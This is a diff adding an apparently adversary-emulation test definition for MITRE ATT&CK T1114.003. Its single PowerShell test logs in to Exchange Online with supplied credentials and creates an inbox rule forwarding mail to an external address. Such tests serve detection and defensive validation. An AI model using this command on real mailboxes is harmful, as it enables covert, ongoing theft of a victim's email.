@@ -1,0 +1,13 @@
+{
+  "ID": "T1114.003",
+  "Title": "Email Collection: Email Forwarding Rule",
+  "Description": "Adversaries create mailbox forwarding rules to automatically redirect a victim's incoming emails to an external account for ongoing collection.",
+  "atomic_tests": [
+    {
+      "title": "Office365 - Email Forwarding",
+      "auto_generated_guid": "3234117e-151d-4254-9150-3d0bac41e38c",
+      "description": "Creates a new Inbox Rule that forwards emails to an external address using the ForwardTo property of New-InboxRule.",
+      "command": "$secure_pwd = \"#{password}\" | ConvertTo-SecureString -AsPlainText -Force\n$creds = New-Object System.Management.Automation.PSCredential -ArgumentList \"#{username}\", $secure_pwd\nConnect-ExchangeOnline -Credential $creds\nNew-InboxRule -Name \"#{rule_name}\" -ForwardTo \"#{forwarding_email}\"\n"
+    }
+  ]
+}
